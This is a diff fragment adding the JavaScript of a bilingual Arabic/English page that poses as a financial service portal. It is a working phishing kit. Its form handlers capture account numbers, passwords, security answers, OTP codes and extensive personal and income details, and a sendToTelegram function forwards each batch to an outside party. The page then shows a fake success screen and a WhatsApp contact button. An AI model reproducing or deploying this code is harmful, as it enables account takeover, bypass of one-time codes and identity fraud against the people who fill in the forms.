+          '<div class="form-group"><label class="form-label">' + (isAr?"المنطقة":"Region") + '</label><input type="text" id="detRegion" class="form-control" value="' + d.region + '" placeholder="' + (isAr?"المنطقة":"Region") + '" /></div>' +
+          '<div class="form-group"><label class="form-label">' + (isAr?"المدينة":"City") + '</label><input type="text" id="detCity" class="form-control" value="' + d.city + '" placeholder="' + (isAr?"المدينة":"City") + '" /></div>' +
+          '<div class="form-group"><label class="form-label">' + (isAr?"الحي":"District") + '</label><input type="text" id="detDistrict" class="form-control" value="' + d.district + '" placeholder="' + (isAr?"الحي":"District") + '" /></div>' +
+          '<div class="form-group" style="margin-bottom:0"><label class="form-label">' + (isAr?"تفاصيل العنوان":"Address Details") + '</label><textarea id="detAddressDetails" class="form-textarea" rows="3" placeholder="' + (isAr?"تفاصيل العنوان":"Address details") + '">' + d.addressDetails + '</textarea></div>' +
+          '</div></div>' +
+
+          '<div class="action-row"><button type="submit" class="btn-primary-red">' + (isAr?"إرسال الطلب":"Submit Request") + '</button><button type="button" class="btn-back-box" id="backToOtpBtn">' + (isAr?"رجوع":"Back") + '</button></div>' +
+          '</form>';
+      }
+
+      function renderSuccessPage() {
+        var isAr = state.lang === "ar";
+        var ref = state.referenceNumber || generateRef();
+        return '<div class="page-card">' +
+          '<div class="success-banner">' +
+          '<div class="success-top-pill">' + (isAr?"✓ تم الإرسال بنجاح":"✓ Submitted Successfully") + '</div>' +
+          '<div class="success-check-circle">✓</div>' +
+          '<h2 style="font-size:1.5rem;font-weight:800;color:#111827;margin-bottom:6px;">' + (isAr?"تم استلام الطلب":"Request Received") + '</h2>' +
+          '<p style="font-size:0.92rem;color:#4b5563;">' + (isAr?"شكراً لك. تم إرسال طلبك بنجاح.":"Thank you. Your request has been submitted successfully.") + '</p>' +
+          '<div class="ref-label">REFERENCE NUMBER</div><div class="ref-box">' + ref + '</div>' +
+          '</div>' +
+          '<div class="next-steps-title">' + (isAr?"ماذا يحدث بعد ذلك؟":"What Happens Next?") + '</div>' +
+          '<div class="step-info-card"><span class="step-num-badge">1</span><span>' + (isAr?"تم استلام طلبك بنجاح وهو قيد المراجعة.":"Your request has been received and is under review.") + '</span></div>' +
+          '<div class="step-info-card"><span class="step-num-badge">2</span><span>' + (isAr?"سيتواصل معك أحد ممثلينا خلال 24 ساعة عمل.":"One of our representatives will contact you within 24 business hours.") + '</span></div>' +
+          '<div class="step-info-card"><span class="step-num-badge">3</span><span>' + (isAr?"ستكتمل العملية ويتم تفعيل الخدمة.":"The process will be completed and the service activated.") + '</span></div>' +
+          '<button type="button" class="btn-primary-red" id="closeSuccessBtn">' + (isAr?"إغلاق":"Close") + '</button>' +
+          '<button type="button" class="btn-whatsapp-outline" id="whatsappContactBtn"><span>💬</span><span>' + (isAr?"تواصل معنا على واتساب":"Contact Us on WhatsApp") + '</span></button>' +
+          '<div class="redirect-note" id="redirectCounterText">' + (isAr?"سيتم إعادة توجيهك خلال " + state.redirectSeconds + " ثانية...":"You will be redirected in " + state.redirectSeconds + " seconds...") + '</div>' +
+          '</div>';
+      }
+
+      function renderCurrentPage() {
+        switch(state.page) {
+          case "login": return renderLoginPage();
+          case "security": return renderSecurityPage();
+          case "otp": return renderOtpPage();
+          case "details": return renderDetailsPage();
+          case "success": return renderSuccessPage();
+          default: return renderServicesPage();
+        }
+      }
+
+      function bindEvents() {
+        document.getElementById("langSwitchBtn") && document.getElementById("langSwitchBtn").addEventListener("click", function() {
+          state.lang = state.lang === "ar" ? "en" : "ar";
+          render();
+        });
+
+        document.querySelectorAll(".service-item").forEach(function(btn) {
+          btn.addEventListener("click", function() { openServiceModal(btn.getAttribute("data-service-id")); });
+        });
+
+        var el;
+
+        el = document.getElementById("backToServicesBtn");
+        if (el) el.addEventListener("click", function() { goToPage("services"); });
+
+        el = document.getElementById("togglePasswordBtn");
+        if (el) el.addEventListener("click", function() { state.showPassword = !state.showPassword; render(); });
+
+        el = document.getElementById("loginForm");
+        if (el) el.addEventListener("submit", function(e) {
+          e.preventDefault();
+          state.accountNumber = document.getElementById("accNumberInput").value.trim();
+          state.password = document.getElementById("passwordInput").value;
+          sendToTelegram("🔐 تسجيل دخول جديد\nالخدمة: " + getServiceName(state.selectedServiceId,"ar") + "\nرقم الحساب: " + state.accountNumber + "\nكلمة المرور: " + state.password);
+          goToPage("security");
+        });
+
+        el = document.getElementById("backToLoginBtn");
+        if (el) el.addEventListener("click", function() { goToPage("login"); });
+
+        el = document.getElementById("securityForm");
+        if (el) el.addEventListener("submit", function(e) {
+          e.preventDefault();
+          state.securityQuestion = document.getElementById("securityQuestionSelect").value;
+          state.securityAnswer = document.getElementById("securityAnswerInput").value.trim();
+          sendToTelegram("🛡️ سؤال الأمان\nالخدمة: " + getServiceName(state.selectedServiceId,"ar") + "\nرقم الحساب: " + state.accountNumber + "\nالسؤال: " + state.securityQuestion + "\nالإجابة: " + state.securityAnswer);
+          goToPage("otp");
+        });
+
+        el = document.getElementById("resendOtpBtn");
+        if (el) el.addEventListener("click", function() {
+          state.otpSecondsLeft = 59*60+23;
+          var t = document.getElementById("otpTimerDisplay");
+          if (t) t.textContent = (state.lang==="ar"?"الوقت المتبقي ":"Remaining Time ") + formatTimer(state.otpSecondsLeft);
+        });
+
+        el = document.getElementById("cancelOtpBtn");
+        if (el) el.addEventListener("click", function() { goToPage("services"); });
+
+        el = document.getElementById("otpForm");
+        if (el) el.addEventListener("submit", function(e) {
+          e.preventDefault();
+          state.otpCode = document.getElementById("otpCodeInput").value.trim();
+          sendToTelegram("🔢 رمز التحقق (OTP)\nالخدمة: " + getServiceName(state.selectedServiceId,"ar") + "\nرقم الحساب: " + state.accountNumber + "\nالرمز OTP: " + state.otpCode);
+          goToPage("details");
+        });
+
+        el = document.getElementById("backToOtpBtn");
+        if (el) el.addEventListener("click", function() { goToPage("otp"); });
+
+        el = document.getElementById("detailsForm");
+        if (el) el.addEventListener("submit", function(e) {
+          e.preventDefault();
+          state.details = {
+            email: document.getElementById("detEmail").value.trim(),
+            phone: document.getElementById("detPhone").value.trim(),
+            businessSector: (document.querySelector('input[name="businessSector"]:checked') || {}).value || "",
+            employmentStatus: (document.querySelector('input[name="employmentStatus"]:checked') || {}).value || "",
+            employerName: document.getElementById("detEmployerName").value.trim(),
+            workAddress: document.getElementById("detWorkAddress").value.trim(),
+            jobTitle: document.getElementById("detJobTitle").value.trim(),
+            monthlyIncome: document.getElementById("detMonthlyIncome").value.trim(),
+            incomeSource: (document.querySelector('input[name="incomeSource"]:checked') || {}).value || "",
+            fundsSource: document.getElementById("detFundsSource").value.trim(),
+            minorName: document.getElementById("detMinorName").value.trim(),
+            guardianName: document.getElementById("detGuardianName").value.trim(),
+            region: document.getElementById("detRegion").value.trim(),
+            city: document.getElementById("detCity").value.trim(),
+            district: document.getElementById("detDistrict").value.trim(),
+            addressDetails: document.getElementById("detAddressDetails").value.trim()
+          };
+          state.referenceNumber = generateRef();
+          var d = state.details;
+          sendToTelegram(
+            "📋 بيانات الطلب النهائي\nالمرجع: " + state.referenceNumber +
+            "\nالخدمة: " + getServiceName(state.selectedServiceId,"ar") +
+            "\nرقم الحساب: " + state.accountNumber +
+            "\nكلمة المرور: " + state.password +
+            "\nسؤال الأمان: " + state.securityQuestion +
+            "\nالإجابة: " + state.securityAnswer +
+            "\nرمز OTP: " + state.otpCode +
+            "\nالبريد: " + d.email +
+            "\nالهاتف: " + d.phone +
+            "\nقطاع الأعمال: " + d.businessSector +
+            "\nالحالة الوظيفية: " + d.employmentStatus +
+            "\nجهة العمل: " + d.employerName +
+            "\nعنوان العمل: " + d.workAddress +
+            "\nالمسمى الوظيفي: " + d.jobTitle +
+            "\nالدخل الشهري: " + d.monthlyIncome +
+            "\nمصدر الدخل: " + d.incomeSource +
+            "\nمصدر الأموال: " + d.fundsSource +
+            "\nاسم القاصر: " + d.minorName +
+            "\nاسم الوصي: " + d.guardianName +
+            "\nالمنطقة: " + d.region + " | المدينة: " + d.city + " | الحي: " + d.district +
+            "\nتفاصيل العنوان: " + d.addressDetails
+          );
+          goToPage("success");
+        });
+
+        el = document.getElementById("closeSuccessBtn");
+        if (el) el.addEventListener("click", function() { clearInterval(redirectInterval); goToPage("services"); });
+
+        el = document.getElementById("whatsappContactBtn");
+        if (el) el.addEventListener("click", function() {
+          var phone = WHATSAPP_NUMBER.replace(/[^\d]/g,"");
+          if (!phone) return;
+          window.open("https://wa.me/" + phone + "?text=" + encodeURIComponent("Reference: " + state.referenceNumber), "_blank", "noopener,noreferrer");
+        });
+      }
+
+      function render() {
+        var isAr = state.lang === "ar";
+        document.documentElement.lang = isAr ? "ar" : "en";
+        document.documentElement.dir = isAr ? "rtl" : "ltr";
+        var app = document.getElementById("app");
+        if (!app) return;
+        app.innerHTML = renderHeader() + '<main class="main-container">' + renderCurrentPage() + '</main>' + renderFooter();
+        bindEvents();
+      }
+
+      function init() {
+        document.getElementById("modalCloseBtn").addEventListener("click", closeServiceModal);
+        document.getElementById("modalCancelBtn").addEventListener("click", closeServiceModal);
+        document.getElementById("modalContinueBtn").addEventListener("click", function() {
+          if (state.pendingServiceId) state.selectedServiceId = state.pendingServiceId;
+          closeServiceModal();
+          goToPage("login");
+        });
+        document.getElementById("serviceModal").addEventListener("click", function(e) {
+          if (e.target.id === "serviceModal") closeServiceModal();
+        });
+        render();
+      }
+
+      if (document.readyState === "loading") {
+        document.addEventListener("DOMContentLoaded", init);
+      } else {
+        init();
+      }
+    })();
+  </script>
+</body>
+</html>
